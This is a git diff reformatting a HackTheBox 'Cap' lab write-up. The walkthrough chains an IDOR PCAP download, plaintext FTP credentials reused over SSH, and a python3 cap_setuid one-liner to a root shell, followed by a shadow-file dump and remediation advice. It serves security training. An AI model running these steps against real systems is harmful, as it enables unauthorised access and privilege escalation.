@@ -1,33 +1,39 @@
 ---
 title: Cap
 date: 2025-08-24 17:30
-description: HTB Cap - Linux Easy - IDOR to PCAP credential leak → SSH → cap_setuid privesc
 platform: HTB
 categories: Machines
 status: 2-In-Progress
 Retired: true
 vip: false
 difficulty: 1-Easy
-finished: 2025-08-25
+finished: 2025-08-25T00:00:00.000Z
 completed: false
+publish: false
+description: HTB Cap - Linux Easy - IDOR to PCAP credential leak → SSH → cap_setuid privesc
 tags:
-  - privesc/python
   - linux
   - htb
   - idor
   - easy
-publish: false
+  - test
 ---
 
 # Cap
-# Synopsis
 
-<img src="./attachments/Cap.png" width="200" height="200">
+## Cap
 
->[!summary]
->- **Foothold:** IDOR on `/data/{id}` → download `0.pcap` → extract plaintext FTP credentials (`nathan:Buck3tH4TF0RM3!`)
->- **Access:** Credential reuse on SSH → shell as `nathan`
->- **PrivEsc:** `cap_setuid` on `/usr/bin/python3.8` → `os.setuid(0)` → root shell
+## Synopsis
+
+<img src="../../../../.gitbook/assets/Cap.png" alt="" height="200" width="200">
+
+> \[!INFO]
+>
+> * **Foothold:** IDOR on `/data/{id}` → download `0.pcap` → extract plaintext FTP credentials (`nathan:Buck3tH4TF0RM3!`)
+> * **Access:** Credential reuse on SSH → shell as `nathan`
+> * **PrivEsc:** `cap_setuid` on `/usr/bin/python3.8` → `os.setuid(0)` → root shell
+
+\#test
 
 | Machine    | Cap                      |
 | ---------- | ------------------------ |
@@ -38,13 +44,15 @@ publish: false
 | Creators   | InfoSecJack              |
 | CVE(s)     | None (logic / misconfig) |
 
----
-## Skills Required 
+***
 
-- Basic Linux command-line navigation
-- HTTP request/response understanding
-- Familiarity with PCAP analysis (Wireshark / tcpdump)
-## Lessons Learned
+### Skills Required
+
+* Basic Linux command-line navigation
+* HTTP request/response understanding
+* Familiarity with PCAP analysis (Wireshark / tcpdump)
+
+### Lessons Learned
 
 1. **Authorisation ≠ Authentication.** A login prompt doesn't mean the app properly restricts what each user can access after login.
 2. **FTP is plaintext.** Any FTP session captured on the wire leaks credentials. In a real engagement, one captured FTP session can unlock an entire environment if passwords are reused.
@@ -54,7 +62,7 @@ publish: false
 6. **Linux capabilities abuse** — understanding how `cap_setuid` differs from SUID and why it's exploitable with a single Python one-liner
 7. **Credential reuse assessment** — always testing recovered credentials across every exposed service before moving on
 
-## Tools Used
+### Tools Used
 
 | Tool      | Purpose in this machine                                                                  |
 | --------- | ---------------------------------------------------------------------------------------- |
@@ -65,25 +73,26 @@ publish: false
 | python3   | Abused `cap_setuid+ep` capability — called `os.setuid(0)` to escalate to root            |
 | linpeas   | Automated local enumeration; flagged the python3.8 capability as a privesc vector        |
 | pspy64    | Monitored running processes for cron jobs or privileged tasks — nothing actionable found |
-## Resources 
 
-| Resource                        | URL                                                                                                                                                                                                                                                                                                                                                                                              | Notes                            |
-| ------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | -------------------------------- |
-| IppSec — Cap                    | [https://www.youtube.com/watch?v=O_z6o2xuvlw](https://www.youtube.com/watch?v=O_z6o2xuvlw)                                                                                                                                                                                                                                                                                                       | Full walkthrough video           |
-| GTFOBins — Python capabilities  | [https://gtfobins.github.io/gtfobins/python/](https://gtfobins.github.io/gtfobins/python/)                                                                                                                                                                                                                                                                                                       | `cap_setuid` one-liner reference |
-| HackTricks — Linux Capabilities | [https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities](https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities)                                                                                                                                                                                                                       | Deep dive on capability classes  |
-| OWASP — IDOR                    | [https://owasp.org/www-chapter-ghana/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References](https://owasp.org/www-chapter-ghana/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References) | Definition and test methodology  |
-| 0xdf — Cap                      | [https://0xdf.gitlab.io/cap](https://0xdf.gitlab.io/2021/10/02/htb-cap.html)                                                                                                                                                                                                                                                                                                                     | Reference writeup post-retire    |
+### Resources
 
----
+| Resource                        | URL                                                                                                                                                                                                                                                                                                                                                                                                       | Notes                            |
+| ------------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------- |
+| IppSec — Cap                    | [https://www.youtube.com/watch?v=O\_z6o2xuvlw](https://www.youtube.com/watch?v=O_z6o2xuvlw)                                                                                                                                                                                                                                                                                                               | Full walkthrough video           |
+| GTFOBins — Python capabilities  | [https://gtfobins.github.io/gtfobins/python/](https://gtfobins.github.io/gtfobins/python/)                                                                                                                                                                                                                                                                                                                | `cap_setuid` one-liner reference |
+| HackTricks — Linux Capabilities | [https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities](https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities)                                                                                                                                                                                                                                | Deep dive on capability classes  |
+| OWASP — IDOR                    | [https://owasp.org/www-chapter-ghana/www-project-web-security-testing-guide/latest/4-Web\_Application\_Security\_Testing/05-Authorization\_Testing/04-Testing\_for\_Insecure\_Direct\_Object\_References](https://owasp.org/www-chapter-ghana/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References) | Definition and test methodology  |
+| 0xdf — Cap                      | [https://0xdf.gitlab.io/cap](https://0xdf.gitlab.io/2021/10/02/htb-cap.html)                                                                                                                                                                                                                                                                                                                              | Reference writeup post-retire    |
 
-# Pre-Engagement
-> [!info] **Prepare the Battlefield**
-> Set the `$TARGET` variable, confirm VPN connectivity (`ping -c 3 $TARGET`), create the directory structure (`recon/`, `exploits/`, `loot/`), and ensure your tools are updated.
+***
 
-## Environment Setup
+## Pre-Engagement
 
-### Directory Creation
+> \[!info] **Prepare the Battlefield** Set the `$TARGET` variable, confirm VPN connectivity (`ping -c 3 $TARGET`), create the directory structure (`recon/`, `exploits/`, `loot/`), and ensure your tools are updated.
+
+### Environment Setup
+
+#### Directory Creation
 
 ```bash
 export MACHINE=Cap
@@ -92,7 +101,7 @@ ln -s ~/Lab/Tools ~/Labs/Platforms/HTB/Machines/$MACHINE/tools
 cd ~/Labs/Platforms/HTB/Machines/$MACHINE
 ```
 
-### .env File
+#### .env File
 
 ```bash
 cat > .env << EOF
@@ -104,12 +113,13 @@ EOF
 source .env && ping $TARGET -c4
 ```
 
-> [!tip] Verify connectivity before scanning. If ICMP is blocked, use `nmap -sn $TARGET` instead.
+> \[!tip] Verify connectivity before scanning. If ICMP is blocked, use `nmap -sn $TARGET` instead.
 
----
-# Reconnaissance
+***
 
-## Quick Scan
+## Reconnaissance
+
+### Quick Scan
 
 ```bash
 # Fast TCP sweep (RustScan for speed)
@@ -121,14 +131,15 @@ PORTS=$(cat recon/open_ports.txt); echo "PORTS=$PORTS" | tee -a .env
 echo "Open TCP Ports: $PORTS"
 ```
 
-## Deep Scan
+### Deep Scan
 
 ```bash
 # Set $PORTS from rustscan output first
 sudo nmap -sC -sV -vv -p $PORTS $TARGET -oN recon/nmap_deep
 ```
 
-### Nmap Scan 
+#### Nmap Scan
+
 ```sh
 PORT   STATE SERVICE REASON         VERSION
 21/tcp open  ftp     syn-ack ttl 63 vsftpd 3.0.3
@@ -149,7 +160,8 @@ PORT   STATE SERVICE REASON         VERSION
 |_http-title: Security Dashboard
 Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
 ```
-## Interesting Ports
+
+### Interesting Ports
 
 | Port | State | Service | Version                         | TCP/UDP | Notes                               |
 | ---- | ----- | ------- | ------------------------------- | ------- | ----------------------------------- |
@@ -159,10 +171,11 @@ Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
 
 **TTL of 63** confirms Linux (64 − 1 hop). Three services, small attack surface — focus goes straight to port 80.
 
----
-# Enumeration
+***
 
-## DNS 
+## Enumeration
+
+### DNS
 
 ```sh
 echo "DOMAIN=cap.htb" | tee -a ~/Labs/Platforms/HTB/Machines/$MACHINE/.env
@@ -170,33 +183,34 @@ source .env
 echo "$TARGET $DOMAIN" | sudo tee -a /etc/hosts
 ```
 
-## FTP (Port 21) - vsftpd 3.0.3 
+### FTP (Port 21) - vsftpd 3.0.3
 
 ```bash
 searchsploit vsftpd 3.0.3
 ```
 
-![](<./attachments/Cap-1.png>)
->A Remote Denial of Service (RDDoS) attack is a malicious attempt to make a server, service, or network unavailable by sending a flood of traffic or specially crafted data from a remote location. - **NOT USEFUL TO GAIN ACCESS**
+![](../../../../.gitbook/assets/Cap-1.png)
+
+> A Remote Denial of Service (RDDoS) attack is a malicious attempt to make a server, service, or network unavailable by sending a flood of traffic or specially crafted data from a remote location. - **NOT USEFUL TO GAIN ACCESS**
 
 ```bash
 ftp 10.10.10.245 21
 # anonymous:anonymous
 ```
 
->Anonymous login disabled
->Anonymous FTP allows users to access public files on a server without needing a personal user ID or password.
+> Anonymous login disabled Anonymous FTP allows users to access public files on a server without needing a personal user ID or password.
 
-![400](<./attachments/Cap-2.png>)
+![400](../../../../.gitbook/assets/Cap-2.png)
 
 Dead end. No anonymous access, no exploitable CVE. Move on.
-## HTTP (Port 80) — Gunicorn / Flask
 
-- Port 80 hosts a web server with a dashboard application.
-- **Web Server Details**: gunicorn running on Ubuntu.
-- **Enumeration**: Used `gobuster` to enumerate directories:
+### HTTP (Port 80) — Gunicorn / Flask
 
-### Directory brute-force (FFUF)
+* Port 80 hosts a web server with a dashboard application.
+* **Web Server Details**: gunicorn running on Ubuntu.
+* **Enumeration**: Used `gobuster` to enumerate directories:
+
+#### Directory brute-force (FFUF)
 
 ```bash
 ffuf -u http://$TARGET/FUZZ -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories.txt -mc 200,301,302,303 -fc 404,403 -t 150 -o recon/ffuf-root.json -of json
@@ -208,59 +222,63 @@ ip                      [Status: 200, Size: 17459, Words: 7275, Lines: 355, Dura
 capture                 [Status: 302, Size: 222, Words: 21, Lines: 4, Duration: 5465ms] # redirect to `data`
 ```
 
-### Application Walkthrough
+#### Application Walkthrough
 
 **Homepage** — `http://$TARGET/` The dashboard identifies the logged-in user as `nathan`. This leaks a valid username immediately.
 
-![](<./attachments/Cap-3.png>)
+![](../../../../.gitbook/assets/Cap-3.png)
 
 **404 page** — `http://$TARGET/404` Flask's default 404 template is served. This confirms the framework and rules out a heavily hardened deployment.
 
-![](<./attachments/Cap-4.png>)
-- View https://0xdf.gitlab.io/cheatsheets/404#flask for more info
+![](../../../../.gitbook/assets/Cap-4.png)
+
+* View https://0xdf.gitlab.io/cheatsheets/404#flask for more info
 
 **IP Config** — `http://$TARGET/ip` Runs `ifconfig` server-side and renders the output. Interesting for internal network recon but not an immediate vector.
 
-![](<./attachments/Cap-5.png>)
+![](../../../../.gitbook/assets/Cap-5.png)
 
 **Network Status** — `http://$TARGET/netstat` Renders `netstat` output. Confirms active connections and listening services.
 
-![](<./attachments/Cap-6.png>)
+![](../../../../.gitbook/assets/Cap-6.png)
 
 **Security Snapshot** — `http://$TARGET/data/2` Clicking "Security Snapshot" triggers a 5-second capture and redirects to `/data/<id>`. The ID is a plain integer incremented per capture. There is no session token, CSRF check, or ownership validation in the URL — the server returns whatever file ID you request.
 
-![](<./attachments/Cap-7.png>)
+![](../../../../.gitbook/assets/Cap-7.png)
 
-### IDOR — Iterating to `/data/0`
+#### IDOR — Iterating to `/data/0`
 
 The current session generated ID 2. Manually changing the URL to `/data/0` returns a capture that predates the current session — belonging to another user (or the system).
 
-![](<./attachments/Cap-8.png>)
+![](../../../../.gitbook/assets/Cap-8.png)
 
 The page shows **72 packets captured** — unlike the near-empty captures for IDs 1 and 2. Download it.
 
-- Download the `o.pcap` and analyze with `wireshark/tcpdump`
+* Download the `o.pcap` and analyze with `wireshark/tcpdump`
 
 ```sh
 curl http://$TARGET/data/0 -o loot/0.pcap
 ```
 
-- Discovered `/data/` directory, which allowed access to files via an IDOR (Insecure Direct Object Reference) vulnerability.
-- URL: `http://10.10.10.245/data/0` displayed a network packet capture (PCAP) file.
-- Iterated through IDs (e.g., `/data/1`, `/data/2`) and found sensitive files, including user credentials in a downloadable file.
-## Vulnerability Table
+* Discovered `/data/` directory, which allowed access to files via an IDOR (Insecure Direct Object Reference) vulnerability.
+* URL: `http://10.10.10.245/data/0` displayed a network packet capture (PCAP) file.
+* Iterated through IDs (e.g., `/data/1`, `/data/2`) and found sensitive files, including user credentials in a downloadable file.
+
+### Vulnerability Table
+
 | Vulnerability | Severity | Proof                                                                       |
 | ------------- | -------- | --------------------------------------------------------------------------- |
 | IDOR          | High     | `http://<TARGET IP>/data/0` — unauthenticated access to another user's PCAP |
-## Pre-Attack Hypothesis
 
-### What I see
+### Pre-Attack Hypothesis
 
-- **Port 21 (FTP, vsftpd 3.0.3):** Anonymous login disabled. `searchsploit` returns only a remote DoS — not useful for access. Dead end unless we recover credentials elsewhere.
-- **Port 22 (SSH):** No known vuln on this version. Useful only if we find credentials.
-- **Port 80 (Flask/Gunicorn):** A "Security Dashboard" — unusual for an easy box. The 404 page exposes Flask's debug template, confirming the framework. The app references a user (`nathan`) and offers a **Security Snapshot** feature that captures 5 seconds of network traffic and stores it as a PCAP. The download URL is `/data/<id>` — a numeric ID with no visible ownership check. This is the lead.
+#### What I see
 
-### My hypothesis
+* **Port 21 (FTP, vsftpd 3.0.3):** Anonymous login disabled. `searchsploit` returns only a remote DoS — not useful for access. Dead end unless we recover credentials elsewhere.
+* **Port 22 (SSH):** No known vuln on this version. Useful only if we find credentials.
+* **Port 80 (Flask/Gunicorn):** A "Security Dashboard" — unusual for an easy box. The 404 page exposes Flask's debug template, confirming the framework. The app references a user (`nathan`) and offers a **Security Snapshot** feature that captures 5 seconds of network traffic and stores it as a PCAP. The download URL is `/data/<id>` — a numeric ID with no visible ownership check. This is the lead.
+
+#### My hypothesis
 
 **Hypothesis:** The `/data/<id>` endpoint is vulnerable to IDOR. The application stores PCAP files indexed by an integer and returns any file to any authenticated user without checking whether the requesting session owns that capture. Iterating to lower IDs (starting from 0) may expose captures generated by other users or the system itself — potentially containing sensitive traffic like plaintext protocol credentials.
 
@@ -268,59 +286,60 @@ curl http://$TARGET/data/0 -o loot/0.pcap
 
 **Alternative if wrong:** No sensitive data in older captures → enumerate vhosts/subdomains, look for Flask debug endpoints (`/console`), or test for SSTI in any user-controlled input field.
 
+***
 
----
-# Exploitation
-> [!fire] **Gain a Foothold**
-> Execute the exploit, catch the shell, and stabilize it (Python PTY / `rlwrap`). Log the exact command and credentials used.
-## Hypothesis check
+## Exploitation
+
+> \[!fire] **Gain a Foothold** Execute the exploit, catch the shell, and stabilize it (Python PTY / `rlwrap`). Log the exact command and credentials used.
+
+### Hypothesis check
 
 **Result:** Correct. `/data/0` contained a prior FTP session transmitted in plaintext. The IDOR gave direct access to credentials that were never meant to be visible.
 
 **What changed:** Nothing — the hypothesis held exactly. The only nuance is that IDs 1 and 2 were effectively empty (our own captures). Always start from 0 on numeric IDOR, not from ID−1.
 
-## Vector
+### Vector
 
-> [!success] **Vector:** IDOR → `data/0` file download → `wireshark` view → plain test leaked reuseable password `ssh/ftp` 
+> \[!success] **Vector:** IDOR → `data/0` file download → `wireshark` view → plain test leaked reuseable password `ssh/ftp`
 
-### Credentials Discovery
+#### Credentials Discovery
 
-  - Analyzed the PCAP file using **Wireshark**
+* Analyzed the PCAP file using **Wireshark**
 
 ```sh
 wireshark 0.pcap
 ```
 
-![](<./attachments/Cap-14.png>)
+![](../../../../.gitbook/assets/Cap-14.png)
 
 > Filter: `ftp` → right-click any packet → **Follow → TCP Stream**
 
 The stream shows a complete FTP login sequence in cleartext:
+
 ```txt
 USER nathan
 PASS Buck3tH4TF0RM3!
 230 Login successful.
 ```
 
->[!IMPORTANT]
->nathan:Buck3tH4TF0RM3!
+> \[!IMPORTANT] nathan:Buck3tH4TF0RM3!
 
 Test across **all** exposed services before moving on.
 
-- Reuseable Password 
-- can be used to ftp and ssh into user `nathan`
+* Reuseable Password
+* can be used to ftp and ssh into user `nathan`
 
 ```bash
 ssh nathan@10.10.10.245 -p 22 # Buck3tH4TF0RM3!
 ```
 
-**Shell context:** `nathan@cap`
-User flag located at `/home/nathan/user.txt`.
+**Shell context:** `nathan@cap` User flag located at `/home/nathan/user.txt`.
 
----
-# Privilege Escalation
+***
 
-## Local Enumeration
+## Privilege Escalation
+
+### Local Enumeration
 
 ```sh
 # Serve linpeas from attacker
@@ -341,57 +360,59 @@ find / -name "user.txt" -readable 2>/dev/null -exec cat {} \;
 ```
 
 **Output**:
-  - User: `nathan` ; user flag locate in `/home/nathan/user.txt`
-  - No `sudo` privileges.
-  
-  `getcap` output:
-  ```sh
-  /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
-  ```
 
-![00](<./attachments/Cap-9.png>)
+* User: `nathan` ; user flag locate in `/home/nathan/user.txt`
+* No `sudo` privileges.
+
+`getcap` output:
+
+```sh
+/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
+```
+
+![00](../../../../.gitbook/assets/Cap-9.png)
 
 `pspy64` was also run — no interesting scheduled tasks or cron jobs found.
 
-### Why This Is Exploitable
+#### Why This Is Exploitable
 
 Linux capabilities are a way to grant specific elevated privileges to a binary without making it full SUID root. `cap_setuid` allows a process to call `setuid()` to change its effective user ID to any UID — including 0 (root). Because `python3.8` carries this capability, any Python process it spawns can call `os.setuid(0)` and then execute commands as root.
 
 This differs from SUID in one important way: the binary itself doesn't run as root, but it _can_ make itself root at will from within the process. GTFOBins documents this exact vector.
-## Privilege Escalation vector
 
-> [!success] **Vector:**  `/usr/bin/python3` had the `cap_setuid+ep` capability, allowing it to set the user ID to any user (including root).
+### Privilege Escalation vector
 
+> \[!success] **Vector:** `/usr/bin/python3` had the `cap_setuid+ep` capability, allowing it to set the user ID to any user (including root).
 
 ```bash
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
-- This spawned a root shell, granting full administrative access.
+* This spawned a root shell, granting full administrative access.
 
-![](<./attachments/Cap-10.png>)
+![](../../../../.gitbook/assets/Cap-10.png)
 
-**Root shell context:** `root@cap`
-Root flag at `/root/root.txt`
+**Root shell context:** `root@cap` Root flag at `/root/root.txt`
 
----
-# Post Exploitation
+***
 
-> [!example] **Loot & Persist**
-> Grab hashes, flags, and configuration secrets. Check for SSH keys and other machines in the environment. 
+## Post Exploitation
 
-- [x] Dump `/etc/shadow` / `SAM` hashes
-- [x] Check for other users / groups
-- [x] Look for flags in home directories
-- [x] Investigate network interfaces / pivoting opportunities
-- [x] Check cron jobs / running processes for persistence clues
-- [x] Search for configuration files with secrets (`config.php`, `.env`, `web.config`)
-- [x] Check bash history: `cat ~/.bash_history`
-- [x] Look for SSH keys in `.ssh/`
-- [x] Enumerate mounted drives: `mount` / `df -h`
+> \[!example] **Loot & Persist** Grab hashes, flags, and configuration secrets. Check for SSH keys and other machines in the environment.
 
-> _"No other users found"_, "No SSH keys discovered"
-## /etc/shadow
+* [x] Dump `/etc/shadow` / `SAM` hashes
+* [x] Check for other users / groups
+* [x] Look for flags in home directories
+* [x] Investigate network interfaces / pivoting opportunities
+* [x] Check cron jobs / running processes for persistence clues
+* [x] Search for configuration files with secrets (`config.php`, `.env`, `web.config`)
+* [x] Check bash history: `cat ~/.bash_history`
+* [x] Look for SSH keys in `.ssh/`
+* [x] Enumerate mounted drives: `mount` / `df -h`
+
+> _"No other users found"_, "No SSH keys discovered"
+
+### /etc/shadow
 
 ```sh
 cat /etc/shadow | grep -F "\$"
@@ -402,10 +423,11 @@ nathan:$6$R9uks4CNctqqxTOR$/PRd4MKFG5NUNxPkdvIedn.WGvkBh9zqcvCRRzgggky1Xcv7ZxTXf
 
 **Summary:** No other users, no SSH keys, no interesting cron jobs. The only loot was `/etc/shadow` hashes, which were not cracked.
 
----
-# Cleanup
-> [!danger] **Cover Your Tracks**
-> Kill reverse shells, remove uploaded payloads, and revert any modified configs. Leave the box as you found it.
+***
+
+## Cleanup
+
+> \[!danger] **Cover Your Tracks** Kill reverse shells, remove uploaded payloads, and revert any modified configs. Leave the box as you found it.
 
 ```bash
 # On target
@@ -418,11 +440,11 @@ rm -f loot/linpeas.sh
 tmux kill-server
 ```
 
----
-# Remediation
+***
 
-> [!summary] **Fix the Root Cause**
-> For each vulnerability, list the actionable fix (patch, config change, principle of least privilege) and assign a priority. 
+## Remediation
+
+> \[!summary] **Fix the Root Cause** For each vulnerability, list the actionable fix (patch, config change, principle of least privilege) and assign a priority.
 
 | Finding                                      | Fix                                                                                                                                                                                                                                                                                         | Priority     |
 | -------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------ |
@@ -430,41 +452,45 @@ tmux kill-server
 | **FTP credentials transmitted in plaintext** | Disable plaintext FTP entirely; enforce FTPS (FTP over TLS) or SFTP (SSH File Transfer Protocol). This prevents any network capture from exposing credentials, regardless of authorisation bugs.                                                                                            | **High**     |
 | **Credential reuse (FTP → SSH)**             | Enforce strict password policies (complexity, rotation) and implement MFA for SSH. Encourage / require users to use unique passwords per service. Better yet, move to SSH key‑based authentication and decommission password logins.                                                        | **High**     |
 | **`cap_setuid` on Python**                   | Remove the `cap_setuid` capability from `/usr/bin/python3.8` using `setcap -r /usr/bin/python3.8`. If Python needs network binding (`cap_net_bind_service`), keep only that capability separately, never combine it with `cap_setuid`. Review all binaries with `getcap -r /` periodically. | **Critical** |
-## Additional Hardening Recommendations
 
-- **Logging & Monitoring:** Alert on unusual access patterns to `/data/*` (e.g., sequential requests, many 404s) and on any `setuid(0)` calls from non‑root processes.
-    
-- **Principle of Least Privilege:** The application should run with a dedicated low‑privileged user, not as `nathan` (who had SSH access). Separate web and shell users.
-    
-- **PCAP Storage:** Encrypt stored PCAP files at rest and restrict read access to only the application process. Never store them in a web‑accessible directory without a secure download handler.
----
-# Trophies
+### Additional Hardening Recommendations
 
-- [x] **user.txt**
-- [x] **root.txt**
+* **Logging & Monitoring:** Alert on unusual access patterns to `/data/*` (e.g., sequential requests, many 404s) and on any `setuid(0)` calls from non‑root processes.
+* **Principle of Least Privilege:** The application should run with a dedicated low‑privileged user, not as `nathan` (who had SSH access). Separate web and shell users.
+* **PCAP Storage:** Encrypt stored PCAP files at rest and restrict read access to only the application process. Never store them in a web‑accessible directory without a secure download handler.
 
-## Credentials
+***
+
+## Trophies
+
+* [x] **user.txt**
+* [x] **root.txt**
+
+### Credentials
+
 | User   | Password / Hash | Service | Found in |
 | ------ | --------------- | ------- | -------- |
 | nathan | Buck3tH4TF0RM3! | FTP/SSH | 0.pcap   |
-## Guided Mode 
 
-| Task | Question                                                                                                                                                                                  | Answer                           |
-| ---- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------- |
-| 1    | How many TCP ports are open?                                                                                                                                                              | 3                                |
-| 2    | After running a "Security Snapshot", the browser is redirected to a path of the format `/[something]/[id]`, where `[id]` represents the id number of the scan. What is the `[something]`? | data                             |
-| 3    | Are you able to get to other users' scans?                                                                                                                                                | yes                              |
-| 4    | What is the ID of the PCAP file that contains sensative data?                                                                                                                             | 0                                |
-| 5    | Which application layer protocol in the pcap file can the sensetive data be found in?                                                                                                     | ftp                              |
-| 6    | We've managed to collect nathan's FTP password. On what other service does this password work?                                                                                            | ssh                              |
-| 7    | **User Flag**:Submit the flag located in the nathan user's home directory.                                                                                                                | [redacted] |
-| 8    | What is the full path to the binary on this machine has special capabilities that can be abused to obtain root privileges?                                                                | /usr/bin/python3.8               |
-| 9    | **Root Flag**:Submit the flag located in root's home directory.                                                                                                                           | [redacted] |
+### Guided Mode
 
----
-# Conclusion
+| Task | Question                                                                                                                                                                                  | Answer             |
+| ---- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------ |
+| 1    | How many TCP ports are open?                                                                                                                                                              | 3                  |
+| 2    | After running a "Security Snapshot", the browser is redirected to a path of the format `/[something]/[id]`, where `[id]` represents the id number of the scan. What is the `[something]`? | data               |
+| 3    | Are you able to get to other users' scans?                                                                                                                                                | yes                |
+| 4    | What is the ID of the PCAP file that contains sensative data?                                                                                                                             | 0                  |
+| 5    | Which application layer protocol in the pcap file can the sensetive data be found in?                                                                                                     | ftp                |
+| 6    | We've managed to collect nathan's FTP password. On what other service does this password work?                                                                                            | ssh                |
+| 7    | **User Flag**:Submit the flag located in the nathan user's home directory.                                                                                                                | \[redacted]        |
+| 8    | What is the full path to the binary on this machine has special capabilities that can be abused to obtain root privileges?                                                                | /usr/bin/python3.8 |
+| 9    | **Root Flag**:Submit the flag located in root's home directory.                                                                                                                           | \[redacted]        |
 
-![](<./attachments/Cap-15.png>)
+***
+
+## Conclusion
+
+![](../../../../.gitbook/assets/Cap-15.png)
 
 Cap is a clean, focused easy box that teaches two concepts well: IDOR as a web foothold vector, and Linux capabilities as a privilege escalation path. Neither technique requires complex exploitation — the value is in recognising the pattern fast and executing cleanly.
 
@@ -474,59 +500,57 @@ The `cap_setuid` escalation is one of the cleaner privesc paths you'll encounter
 
 **Recommended for:** anyone starting their CPTS academy path who wants a low-noise, high-clarity machine to practice web enumeration methodology and build the local enumeration reflex.
 
+### Live Rabbit Holes Log
 
+| # | Path tried                | Time spent | Why it failed                                 | What I learned                                                  |
+| - | ------------------------- | ---------- | --------------------------------------------- | --------------------------------------------------------------- |
+| 1 | vsftpd 3.0.3 searchsploit | \~5 min    | Only remote DoS — no RCE, no auth bypass      | Always check what class of vuln an exploit is before chasing it |
+| 2 | Anonymous FTP             | \~3 min    | Login rejected outright                       | Confirm anon is enabled before spending time on it              |
+| 3 | PCAP IDs 1 and 2          | \~5 min    | Near-empty captures — our own session traffic | Always start IDOR iteration from 0, not from current ID−1       |
 
-## Live Rabbit Holes Log
+***
 
-|#|Path tried|Time spent|Why it failed|What I learned|
-|---|---|---|---|---|
-|1|vsftpd 3.0.3 searchsploit|~5 min|Only remote DoS — no RCE, no auth bypass|Always check what class of vuln an exploit is before chasing it|
-|2|Anonymous FTP|~3 min|Login rejected outright|Confirm anon is enabled before spending time on it|
-|3|PCAP IDs 1 and 2|~5 min|Near-empty captures — our own session traffic|Always start IDOR iteration from 0, not from current ID−1|
+### Feynman Review
 
----
-## Feynman Review
-
-### Explain the vulnerability — why does it exist?
+#### Explain the vulnerability — why does it exist?
 
 The developer built a feature that captures network traffic and stores each capture as a file, named by a simple incrementing number. When you click "download," the app takes whatever number is in the URL and returns that file — it never checks whether _you_ created it. This is the same mistake as building a library where anyone can check out any book just by knowing the book number, with no library card required.
 
 The root cause is a missing authorisation check. The app authenticates you (you must be logged in), but it never _authorises_ you (it never checks whether the resource you're requesting belongs to you). Authentication and authorisation are separate concerns, and skipping the second one while implementing the first creates IDOR.
 
-### Explain the full attack chain in plain English
+#### Explain the full attack chain in plain English
 
 The web app lets users record 5 seconds of network activity. Those recordings are stored with sequential numbers. By changing the number in the URL to 0, we accessed a recording made much earlier — before we ever logged in. That recording captured someone logging into the FTP service, and because FTP sends passwords in plain text (no encryption), the password was sitting there in the recording to read. That same password happened to work on the SSH service too, which gave us a proper terminal on the machine. Once inside, we noticed that the Python program had a special permission that lets it change which user it's running as. We used one line of Python to tell it to become the root user, then opened a new terminal as root.
 
-### Where did I get stuck and why?
+#### Where did I get stuck and why?
 
 No significant sticking points on this machine. The IDOR was visible from the first look at the URL structure. The main risk would have been not starting iteration at ID 0 — if I had only tried IDs around my current session ID, I would have found empty captures and potentially rabbit-holed elsewhere.
 
-### What concept was missing from my knowledge before this machine?
+#### What concept was missing from my knowledge before this machine?
 
 **Linux capabilities vs SUID** — I knew SUID binaries escalate privilege, but I hadn't deeply internalised that capabilities are a more granular system. `cap_setuid` is specifically dangerous because it lets a process voluntarily elevate to root UID without the binary itself being SUID. `getcap -r /` needs to be a reflex in every local enumeration pass, not an afterthought.
 
-### What I'd do differently next time
+#### What I'd do differently next time
 
-- Run `getcap -r / 2>/dev/null` manually _before_ waiting for linpeas — it's a fast one-liner and capabilities are a common easy-box privesc vector.
-- Always iterate IDOR from ID 0, not just ±1 from the current ID.
-- After finding credentials, test them on _every_ exposed service (FTP and SSH both) before moving on — reuse is common on HTB easy boxes.
+* Run `getcap -r / 2>/dev/null` manually _before_ waiting for linpeas — it's a fast one-liner and capabilities are a common easy-box privesc vector.
+* Always iterate IDOR from ID 0, not just ±1 from the current ID.
+* After finding credentials, test them on _every_ exposed service (FTP and SSH both) before moving on — reuse is common on HTB easy boxes.
 
+***
 
+### Exam Module Mapping
 
----
+| CPTS Module                              | How Cap reinforces it                                                                 |
+| ---------------------------------------- | ------------------------------------------------------------------------------------- |
+| Web Attacks (IDOR)                       | Core foothold — textbook IDOR on a numeric object ID with no authorisation check      |
+| File Inclusion / Sensitive Data Exposure | PCAP download exposes sensitive data; same "unauthenticated file access" class of bug |
+| Linux Privilege Escalation               | `cap_setuid` abuse — capabilities section specifically                                |
+| Password Attacks (Credential Reuse)      | FTP creds → SSH reuse; always test recovered creds across all services                |
+| Network Traffic Analysis                 | Wireshark TCP stream follow to extract plaintext FTP credentials from PCAP            |
 
-## Exam Module Mapping
+#### Techniques from this machine to remember for the exam
 
-|CPTS Module|How Cap reinforces it|
-|---|---|
-|Web Attacks (IDOR)|Core foothold — textbook IDOR on a numeric object ID with no authorisation check|
-|File Inclusion / Sensitive Data Exposure|PCAP download exposes sensitive data; same "unauthenticated file access" class of bug|
-|Linux Privilege Escalation|`cap_setuid` abuse — capabilities section specifically|
